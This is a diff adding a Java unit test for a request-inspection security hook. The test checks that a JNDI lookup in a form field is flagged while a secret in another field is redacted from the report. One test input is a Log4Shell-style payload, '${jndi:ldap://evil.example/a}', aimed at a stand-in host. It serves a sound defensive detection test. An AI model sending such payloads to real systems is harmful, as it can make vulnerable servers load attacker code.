@@ -140,6 +140,17 @@ final class OhMyRaspHooksRequestBodyTest {
     assertFalse(recorded.contains("note"), recorded);
   }
 
+  /** The same for a rule that decides on the request as it enters and reports a copy with its match redacted. */
+  @Test
+  void aRequestRulesFindingOnAParsedFormShowsNoOtherField() {
+    OhMyRaspHooks.enterHttpRequest(new FormRequest(Map.of("note", new String[] {"hunter2-Secret"},
+        "q", new String[] {"${jndi:ldap://evil.example/a}"})), new OhMyRaspHooksPolicyTest.FakeResponse());
+    String recorded = eventText();
+    assertTrue(recorded.contains("\"algorithm\":\"request_jndi_lookup\""), recorded);
+    assertFalse(recorded.contains("hunter2"), recorded);
+    assertFalse(recorded.contains("note"), recorded);
+  }
+
   /** A POST whose container parsed a form body: the parameters are not in the query string. */
   public static class FormRequest {
     private final Map<String, String[]> parameters;
